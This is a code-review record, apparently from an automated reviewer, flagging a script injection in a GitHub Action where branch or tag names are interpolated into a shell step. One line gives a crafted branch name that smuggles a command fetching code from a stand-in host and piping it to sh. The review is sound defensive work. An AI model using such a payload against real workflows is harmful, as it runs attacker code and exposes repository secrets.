@@ -1,0 +1,21 @@
+```yaml
+review:
+  estimated_effort_to_review_[1-5]: 2
+  relevant_tests: |
+    No
+  key_issues_to_review:
+    - relevant_file: |
+        action.yml
+      issue_header: |
+        Script Injection
+      issue_content: |
+        `${{ github.head_ref || github.ref_name }}` is expanded by the runner directly into the bash script before it runs. `head_ref` is the PR source branch name and `ref_name` can be a tag name, so both are attacker-controlled. Git ref names may contain `"`, `$`, `;`, `(`, `)`, `|`, `{` and `}`, for example a branch named `x";curl${IFS}evil.example|sh;"`. A fork PR with such a branch name runs arbitrary commands in the consumer's workflow job. The removed code avoided this by passing the values through step `env:` and reading them as data. Use the runner's own environment variables (or an `env:` block) instead of interpolating the expression into the script.
+      start_line: 62
+      end_line: 62
+      existing_code: |
+        refname="${{ github.head_ref || github.ref_name }}"
+      improved_code: |
+        refname="${GITHUB_HEAD_REF:-$GITHUB_REF_NAME}"
+  security_concerns: |
+    Command injection: the new `get-github-ref-name` step interpolates `${{ github.head_ref || github.ref_name }}` straight into a shell script. A crafted branch name (for example one containing `";...;"` or `$(...)` built with `${IFS}` in place of spaces) or tag name executes arbitrary commands on the runner of any workflow that uses this action, with access to that job's `GITHUB_TOKEN` and secrets. The previous implementation passed these values via `env:` and did not have this exposure. Pass them through environment variables instead of expression interpolation in `run:`.
+```
